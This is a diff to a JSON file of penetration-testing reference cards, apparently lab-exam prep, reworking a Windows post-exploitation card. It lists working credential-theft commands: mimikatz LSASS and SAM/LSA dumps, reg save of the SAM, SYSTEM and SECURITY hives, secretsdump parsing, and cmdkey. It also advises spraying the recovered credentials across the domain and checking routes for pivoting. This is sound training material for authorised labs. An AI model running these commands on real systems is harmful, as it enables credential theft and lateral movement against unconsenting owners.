@@ -17706,20 +17706,20 @@
   "description": "After getting admin/SYSTEM on a standalone Windows box: dump local SAM, check for stored creds, and check if the box is domain-joined. If it is — switch to AD Set workflow.",
   "commands": [
    {
-    "cmd": "impacket-secretsdump ./user:'password'@$IP",
-    "explanation": "SAM, LSA and cached credentials in one pass. The ./ prefix is local authentication"
+    "cmd": "type C:\\Users\\Administrator\\Desktop\\proof.txt & whoami & hostname & ipconfig",
+    "explanation": "Step one, before anything else: the flag with whoami, hostname and the IP in a single frame. A revert takes this with it"
    },
    {
-    "cmd": "cmdkey /list",
-    "explanation": "Stored credentials from Credential Manager, occasionally a plaintext password"
+    "cmd": "mimikatz.exe \"privilege::debug\" \"sekurlsa::logonpasswords\" \"sekurlsa::tickets\" \"exit\"",
+    "explanation": "Step two: LSASS. Plaintext passwords, NT hashes and Kerberos tickets for every session on the box - the richest single source there is"
    },
    {
-    "cmd": "systeminfo | findstr /i \"domain\"",
-    "explanation": "WORKGROUP means standalone. A real domain name means you are in the AD workflow and the hashes may be domain credentials"
+    "cmd": "reg save HKLM\\SAM sam.bak & reg save HKLM\\SYSTEM sys.bak & reg save HKLM\\SECURITY sec.bak",
+    "explanation": "The other three stores. SECURITY is the one people skip and it holds the DCC2 cache and cleartext service-account passwords"
    },
    {
-    "cmd": "type C:\\Users\\Administrator\\Desktop\\proof.txt",
-    "explanation": "Read the privileged flag, and screenshot it alongside whoami and the host's IP configuration in one frame"
+    "cmd": "ipconfig /all & route print & netstat -ano | findstr LISTENING",
+    "explanation": "Step three: does this host reach somewhere the last one did not. A second NIC or an unseen route is a pivot"
    }
   ],
   "links": [
@@ -17785,19 +17785,24 @@
   ],
   "alternatives": [
    {
-    "cmd": "mimikatz.exe \"privilege::debug\" \"lsadump::sam\" \"exit\"",
-    "explanation": "Local SAM hashes read from the hive with mimikatz",
-    "note": "Needs SYSTEM, because the SAM hive is locked. Also heavily signatured - expect AV to remove the binary."
+    "cmd": "impacket-secretsdump -sam sam.bak -system sys.bak -security sec.bak LOCAL",
+    "explanation": "Parse the saved hives on Kali. -security is what turns the DCC2 cache and the _SC_ service passwords into readable output"
    },
    {
-    "cmd": "mimikatz.exe \"privilege::debug\" \"sekurlsa::logonpasswords\" \"exit\"",
-    "explanation": "In-memory credentials with mimikatz: NT hashes, Credential Manager plaintext and wdigest where enabled",
-    "note": "Needs SeDebugPrivilege from an elevated prompt. Reads LSASS, so it is the command most likely to be blocked."
+    "cmd": "dir C:\\windows.old\\Windows\\System32\\config\\",
+    "explanation": "The fourth store. Old hives here held the account that reached the DC in two of the three challenge labs while the live SAM showed nothing"
    },
    {
-    "cmd": "reg save HKLM\\SAM sam.bak && reg save HKLM\\SYSTEM sys.bak",
-    "explanation": "Save the hives and extract them on Kali - the offline route when mimikatz cannot run",
-    "note": "Needs an elevated shell. These two hives give the SAM; add SECURITY for LSA secrets."
+    "cmd": "mimikatz.exe \"privilege::debug\" \"lsadump::sam\" \"lsadump::secrets\" \"lsadump::cache\" \"exit\"",
+    "explanation": "The same three stores from inside mimikatz when you would rather not write files to disk"
+   },
+   {
+    "cmd": "systeminfo | findstr /i \"domain\" & nltest /dsgetdc:<DOMAIN>",
+    "explanation": "Step four: domain-joined or not. It decides whether the loot gets filed or sprayed across the domain"
+   },
+   {
+    "cmd": "cmdkey /list",
+    "explanation": "Stored credentials usable with runas /savecred without ever knowing the password"
    }
   ],
   "install": "mimikatz is not on the target for you - transfer mimikatz.exe yourself. Kali ships a copy under /usr/share/windows-resources/mimikatz when that package is installed.",
@@ -17821,6 +17826,11 @@
     "id": "v3-wpe-8",
     "title": "WiFi and browser credential extraction",
     "why": "saved WiFi and browser passwords as reuse candidates"
+   },
+   {
+    "id": "v3-adx-7",
+    "title": "Mimikatz reference commands",
+    "why": "every mimikatz module in one place, with the syntax"
    }
   ]
  },
@@ -21058,7 +21068,7 @@
    }
   ],
   "expected": "secretsdump prints SAM hashes as user:rid:lm:nt, then cached domain credentials as $DCC2$ lines, then LSA secrets. cmdkey /list prints each stored credential's target and type, or states there are no stored credentials. The systeminfo line shows WORKGROUP or a real domain name. nltest returns the DC name and site, or ERROR_NO_SUCH_DOMAIN.",
-  "interpretation": "The ./ prefix is local authentication: present a local account with a domain prefix and you get a logon failure that reads exactly like a wrong password. On the privilege question, be more precise than the blanket rule. lsadump::sam reads the locked SAM hive and genuinely does need SYSTEM. privilege::debug and sekurlsa::logonpasswords need SeDebugPrivilege, which a local administrator holds from an elevated, high-integrity prompt - the claim that mimikatz always needs SYSTEM is true of a non-elevated admin shell, which is what you get by default over RDP, and that is where the confusion comes from. When LSASS access does fail, mimikatz reports an acquireLSA handle-on-memory error rather than printing nothing, so the error text tells you which problem you have. The more likely obstacle is AV: mimikatz.exe is among the most heavily signatured binaries in existence and is routinely deleted on write or on execution, so a file that vanishes is the expected failure and not a transfer fault - fall back to the remote dump or the saved-hive route, neither of which touches LSASS. That also marks the boundary of what this card can get you: only the LSASS commands reach a logged-on domain user's in-memory material, which is precisely why they are the ones that get blocked. Capture evidence as you go - the whoami output, the host's IP configuration and the dumped material together, on the host they came from - because reconstructing which hash came from which box at hour eight does not work. Then take every credential back through the new-credential loop.",
+  "interpretation": "The ./ prefix is local authentication: present a local account with a domain prefix and you get a logon failure that reads exactly like a wrong password. On the privilege question, be more precise than the blanket rule. lsadump::sam reads the locked SAM hive and genuinely does need SYSTEM. privilege::debug and sekurlsa::logonpasswords need SeDebugPrivilege, which a local administrator holds from an elevated, high-integrity prompt - the claim that mimikatz always needs SYSTEM is true of a non-elevated admin shell, which is what you get by default over RDP, and that is where the confusion comes from. When LSASS access does fail, mimikatz reports an acquireLSA handle-on-memory error rather than printing nothing, so the error text tells you which problem you have. The more likely obstacle is AV: mimikatz.exe is among the most heavily signatured binaries in existence and is routinely deleted on write or on execution, so a file that vanishes is the expected failure and not a transfer fault - fall back to the remote dump or the saved-hive route, neither of which touches LSASS. That also marks the boundary of what this card can get you: only the LSASS commands reach a logged-on domain user's in-memory material, which is precisely why they are the ones that get blocked. Capture evidence as you go - the whoami output, the host's IP configuration and the dumped material together, on the host they came from - because reconstructing which hash came from which box at hour eight does not work. Then take every credential back through the new-credential loop.\n\nSame order as the standalone card: flag and screenshot, then every credential store rather than the first that works, then what this host reaches. On the AD set the difference is what happens next - everything you pull here gets sprayed across the domain immediately rather than filed, because a local administrator hash on one member server is frequently the local administrator on the next.",
   "decision": [
    {
     "set": "done_find",
@@ -21112,6 +21122,11 @@
     "id": "v3-sa-postwin-standalone",
     "title": "Windows post-exploit — dump local creds & check for AD",
     "why": "the standalone version, without the domain checks"
+   },
+   {
+    "id": "v3-adx-7",
+    "title": "Mimikatz reference commands",
+    "why": "every mimikatz module in one place, with the syntax"
    }
   ]
  },
